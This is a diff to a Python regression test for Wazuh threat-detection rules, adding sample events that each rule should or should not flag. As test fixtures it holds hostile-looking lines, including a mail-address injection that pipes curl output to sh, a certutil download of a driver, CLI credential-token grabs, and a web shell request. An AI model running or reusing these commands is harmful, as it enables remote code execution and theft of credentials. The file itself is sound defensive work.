@@ -1,7 +1,10 @@
 """Regression tests for the Emerging Threats rule patterns.
 
-Checks each rule's <field> conditions against Wazuh-style sample values. It
-can't replace wazuh-logtest, but it catches regex and escaping mistakes in CI.
+Checks each rule's <field>, <url>, <match> and <regex> conditions against
+Wazuh-style sample values. It can't replace wazuh-logtest, but it catches regex
+and escaping mistakes in CI. <url> is checked against the event's "url" key,
+<match> and <regex> against "full_log". Every rule in the Emerging Threats
+files must have at least one positive and one negative case.
 
 Wazuh's eventchannel decoder keeps Windows path backslashes doubled, so sample
 values use '\\\\' (two backslash characters) per separator, like alerts.json.
@@ -19,9 +22,11 @@ HERE = Path(__file__).resolve().parent
 sys.path.insert(0, str(HERE))
 from validate_rules import python_compatible  # noqa: E402
 
-PATH = HERE.parent / "Emerging Threats" / "150000-emerging_threats.xml"
-root = ET.fromstring("<root>" + PATH.read_text(encoding="utf-8").split("-->", 1)[1] + "</root>")
-rules = {r.get("id"): r for r in root.iter("rule")}
+ET_DIR = HERE.parent / "Emerging Threats"
+rules = {}
+for path in sorted(ET_DIR.glob("*.xml")):
+    root = ET.fromstring("<root>" + path.read_text(encoding="utf-8").split("-->", 1)[1] + "</root>")
+    rules.update({r.get("id"): r for r in root.iter("rule")})
 
 
 def W(p):
@@ -29,15 +34,28 @@ def W(p):
     return p.replace("\\", "\\\\")
 
 
+CONDITION_KEY = {"url": "url", "match": "full_log", "regex": "full_log"}
+
+
 def matches(rid, event):
-    for f in rules[rid].findall("field"):
-        name = f.get("name")
+    for f in rules[rid]:
+        if f.tag == "field":
+            name = f.get("name")
+        elif f.tag in CONDITION_KEY:
+            name = CONDITION_KEY[f.tag]
+        else:
+            continue
         if name not in event:
             if f.get("negate") == "yes":
                 continue
             return False
         pat = f.text.strip()
-        hit = bool(re.search(python_compatible(pat), event[name])) if f.get("type") == "pcre2" else bool(re.search(pat, event[name]))
+        if f.get("type") == "pcre2":
+            hit = bool(re.search(python_compatible(pat), event[name]))
+        elif f.tag == "match":
+            hit = pat in event[name]  # OS_Match without anchors is a substring test
+        else:
+            hit = bool(re.search(pat, event[name]))
         if f.get("negate") == "yes":
             hit = not hit
         if not hit:
@@ -99,11 +117,98 @@ cases = [
     ("150095", True, {E + "image": W(r"C:\Users\a\.bun\bin\bun.exe"), E + "commandLine": "bun run tanstack_runner.js"}),
 ]
 
+L = "eventdata."  # Sysmon for Linux
+cases += [
+    ("152000", True, {E + "parentImage": W(r"C:\Program Files (x86)\ScreenConnect Client (1a2b)\ScreenConnect.WindowsClient.exe"), E + "parentCommandLine": '"ScreenConnect.WindowsClient.exe" "RunFile" "x"', E + "image": W(r"C:\Windows\System32\cmd.exe"), E + "commandLine": W(r'cmd.exe /c "C:\Windows\Temp\ScreenConnect\26.1\update_1a2b3c4d.bat"')}),
+    ("152000", False, {E + "parentImage": W(r"C:\Program Files (x86)\ScreenConnect Client (1a2b)\ScreenConnect.WindowsClient.exe"), E + "parentCommandLine": "ScreenConnect.WindowsClient.exe", E + "image": W(r"C:\Windows\System32\cmd.exe"), E + "commandLine": "cmd.exe /c ipconfig"}),
+    ("152001", True, {E + "commandLine": W(r'msiexec.exe /a "C:\Users\a\AppData\Local\Temp\wupdate_1a2b3c4d.msi" /qn TARGETDIR=C:\Users\a\AppData\Local\wclient_1a2b3c4d')}),
+    ("152001", False, {E + "commandLine": W(r'msiexec.exe /i "C:\Temp\ScreenConnect.ClientSetup.msi" /qn')}),
+    ("152002", True, {E + "image": W(r"C:\Users\a\AppData\Local\wclient_1a2b3c4d\ScreenConnect\WindowsUpdate.WindowsClient.exe")}),
+    ("152002", False, {E + "image": W(r"C:\Program Files (x86)\ScreenConnect Client (1a2b)\ScreenConnect.WindowsClient.exe")}),
+    ("152003", True, {E + "queryName": "relay.masterdarky.com"}),
+    ("152003", False, {E + "queryName": "masterdarky.com.example.org"}),
+    ("152005", True, {E + "parentImage": W(r"C:\Program Files\AhsayCBS\bin\cbssvcX64.exe"), E + "image": W(r"C:\Windows\System32\curl.exe")}),
+    ("152005", False, {E + "parentImage": W(r"C:\Program Files\AhsayCBS\bin\cbssvcX64.exe"), E + "image": W(r"C:\Program Files\AhsayCBS\java\bin\java.exe")}),
+    ("152006", True, {E + "commandLine": "certutil -urlcache -f http://x/WinRing0x64.sys C:\\ProgramData\\WinRing0x64.sys"}),
+    ("152006", False, {E + "commandLine": "certutil -urlcache -f http://x/driver.sys"}),
+    ("152010", True, {E + "image": W(r"C:\Users\dev\AppData\Local\Temp\bun-dl-8f3a\bun-windows-x64\bun.exe")}),
+    ("152010", False, {E + "image": W(r"C:\Users\dev\.bun\bin\bun.exe")}),
+    ("152011", True, {L + "image": "/tmp/bun-dl-8f3a/bun-linux-x64/bun"}),
+    ("152011", False, {L + "image": "/home/dev/.bun/bin/bun"}),
+    ("152012", True, {E + "parentImage": W(r"C:\Users\dev\AppData\Local\Temp\bun-dl-1\bun.exe"), E + "commandLine": "gh auth token"}),
+    ("152012", False, {E + "parentImage": W(r"C:\Users\dev\AppData\Local\Temp\bun-dl-1\bun.exe"), E + "commandLine": "gh pr list"}),
+    ("152013", True, {L + "parentImage": "/tmp/bun-dl-1/bun", L + "commandLine": "az account get-access-token --output json"}),
+    ("152013", False, {L + "parentImage": "/usr/bin/bash", L + "commandLine": "az account get-access-token"}),
+    ("152014", True, {E + "targetFilename": W(r"C:\src\app\.vscode\setup.mjs")}),
+    ("152014", True, {E + "targetFilename": W(r"C:\Users\dev\AppData\Local\Temp\math_0f8fad5b-d9cb-469f-a165-70867728950e.js")}),
+    ("152014", False, {E + "targetFilename": W(r"C:\src\app\scripts\setup.mjs")}),
+    ("152015", True, {L + "targetFilename": "/home/dev/src/app/.claude/setup.mjs"}),
+    ("152015", False, {L + "targetFilename": "/home/dev/src/app/setup.mjs"}),
+    ("152016", True, {E + "queryName": "api.npm-cache.com"}),
+    ("152016", False, {E + "queryName": "registry.npmjs.org"}),
+    ("152020", True, {E + "targetFilename": W(r"C:\Python312\Lib\site-packages\cook.pth")}),
+    ("152020", False, {E + "targetFilename": W(r"C:\Python312\Lib\site-packages\distutils-precedence.pth")}),
+    ("152021", True, {L + "targetFilename": "/tmp/.pc_once_72129118c59f5636c0bb"}),
+    ("152021", True, {L + "targetFilename": "/usr/lib/python3/dist-packages/../site-packages/cook.pth"}),
+    ("152021", False, {L + "targetFilename": "/usr/lib/python3.12/site-packages/cookiecutter.pth"}),
+    ("152022", True, {E + "queryName": "www.litellm.dev"}),
+    ("152022", False, {E + "queryName": "docs.litellm.ai"}),
+    ("152023", True, {L + "targetFilename": "/home/ci/.config/systemd/user/sysmon.service"}),
+    ("152023", False, {L + "targetFilename": "/etc/systemd/system/sysmon.service"}),
+    ("152024", True, {L + "commandLine": "tar -czf /tmp/tpcp.tar.gz payload.enc session.key.enc"}),
+    ("152024", False, {L + "commandLine": "tar -czf /tmp/backup.tar.gz /etc"}),
+    ("152030", True, {E + "commandLine": "lynx.exe --file C:\\data --mode fast --noprint"}),
+    ("152030", False, {E + "commandLine": "lynx.exe --mode fast"}),
+    ("152031", True, {E + "image": W(r"C:\Users\a\Downloads\GoldenDMSA.exe")}),
+    ("152031", False, {E + "image": W(r"C:\Windows\System32\dsa.exe")}),
+    ("152032", True, {E + "commandLine": "x.exe bruteforce -s S-1-5-21-111-222-333 -d corp.local -k 0011aabb"}),
+    ("152032", False, {E + "commandLine": "x.exe -s S-1-5-21-111-222-333 -d corp.local -k 0011aabb"}),
+    ("152033", True, {E + "image": W(r"C:\Windows\System32\SystemSettingsAdminFlows.exe"), E + "commandLine": "SystemSettingsAdminFlows.exe Defender RTP 1"}),
+    ("152033", True, {E + "image": W(r"C:\Windows\System32\SystemSettingsAdminFlows.exe"), E + "commandLine": "SystemSettingsAdminFlows.exe Defender SubmitSamplesConsent 0"}),
+    ("152033", False, {E + "image": W(r"C:\Windows\System32\SystemSettingsAdminFlows.exe"), E + "commandLine": "SystemSettingsAdminFlows.exe SetInternetTime 1"}),
+    ("152034", True, {E + "image": W(r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"), E + "commandLine": "powershell -c \"$c=[ADSI]('WinNT://PC'); $u=$c.Create('User','x'); $u.SetInfo()\""}),
+    ("152034", False, {E + "image": W(r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"), E + "commandLine": "powershell -c \"[ADSI]'LDAP://CN=Users,DC=corp'\""}),
+    ("152035", True, {E + "imageLoaded": W(r"C:\Users\a\Desktop\offreg.dll"), E + "image": W(r"C:\Users\a\Desktop\tool.exe")}),
+    ("152035", False, {E + "imageLoaded": W(r"C:\Windows\System32\offreg.dll"), E + "image": W(r"C:\Windows\System32\dism.exe")}),
+    ("152036", True, {E + "targetFilename": W(r"C:\Users\Public\Downloads\NTUSER.DAT")}),
+    ("152036", False, {E + "targetFilename": W(r"C:\Users\bob\NTUSER.DAT")}),
+    ("152036", False, {E + "targetFilename": W(r"C:\Users\bob\AppData\Local\Microsoft\Windows\UsrClass.dat")}),
+    ("152037", True, {E + "queryName": "10.0.0.5.nip.io"}),
+    ("152037", False, {E + "queryName": "nip.io.example.com"}),
+    ("152040", True, {L + "image": "/usr/bin/kmod", L + "commandLine": "/sbin/modprobe -q -- crypto-authencesn(hmac(sha256),cbc(aes))"}),
+    ("152040", False, {L + "image": "/usr/sbin/modprobe", L + "commandLine": "modprobe nf_tables"}),
+    ("152050", True, {"url": "/wp-content/plugins/wp2shell_a1b2/shell.php?cmd=id"}),
+    ("152050", False, {"url": "/wp-content/plugins/wp2shell_a1b2/readme.txt"}),
+    ("152051", True, {"full_log": '203.0.113.9 - - [04/Dec/2026:10:00:00 +0000] "POST /wp-json/batch/v1 HTTP/1.1" 207 512 "-" "wp2shell"'}),
+    ("152051", False, {"full_log": '203.0.113.9 - - [04/Dec/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0"'}),
+    ("152052", True, {"full_log": '198.51.100.7 - - [04/Dec/2026:10:00:00 +0000] "GET /cgi-bin/x HTTP/1.1" 404 0 "-" "libredtail-http"'}),
+    ("152052", False, {"full_log": '198.51.100.7 - - [04/Dec/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 0 "-" "curl/8.5"'}),
+    ("152053", True, {"url": "/hax.jspws?cmd=whoami"}),
+    ("152053", False, {"url": "/app/rest/server"}),
+    ("152055", True, {"full_log": "postfix/smtpd[123]: warning: Illegal address syntax from unknown[203.0.113.5] in RCPT command: <x$(curl http://x/a|sh)@corp.local>"}),
+    ("152055", False, {"full_log": "postfix/smtpd[123]: warning: Illegal address syntax from unknown[203.0.113.5] in RCPT command: <bad address@corp.local>"}),
+    ("152056", True, {L + "parentCommandLine": "/bin/sh -c /opt/zimbra/data/tmp/.swatchdog_script", L + "commandLine": "snmptrap -v2c ZIMBRA-MIB::zmServiceName s 'mta;id' ZIMBRA-MIB::zmServiceStatus i 1"}),
+    ("152056", False, {L + "parentCommandLine": "/bin/sh -c /opt/zimbra/data/tmp/.swatchdog_script", L + "commandLine": "snmptrap -v2c ZIMBRA-MIB::zmServiceName s 'mta' ZIMBRA-MIB::zmServiceStatus i 1"}),
+    ("152060", True, {E + "image": W(r"C:\PerfLogs\procdump64.exe")}),
+    ("152060", False, {E + "image": W(r"C:\Tools\Sysinternals\procdump64.exe")}),
+    ("152061", True, {E + "image": W(r"C:\ProgramData\HideUL_x64.exe")}),
+    ("152061", False, {E + "image": W(r"C:\ProgramData\Hide.exe")}),
+    ("152062", True, {E + "targetFilename": W(r"D:\Shares\Finance\q3.xlsx.locked_wip")}),
+    ("152062", False, {E + "targetFilename": W(r"D:\Shares\Finance\q3.xlsx.locked")}),
+]
+
+# Every rule added from the H2 2026 file on needs a positive and a negative case.
+covered = {(rid, expected) for rid, expected, _ in cases}
+missing = [rid for rid in rules if int(rid) >= 152000 and not {(rid, True), (rid, False)} <= covered]
+
 failed = 0
 for rid, expected, event in cases:
     got = matches(rid, event)
     if got != expected:
         failed += 1
         print(f"FAIL {rid}: expected {expected}, got {got} for {event}")
+for rid in missing:
+    failed += 1
+    print(f"FAIL {rid}: needs at least one positive and one negative case")
 print(f"{len(cases) - failed}/{len(cases)} cases passed")
 sys.exit(1 if failed else 0)
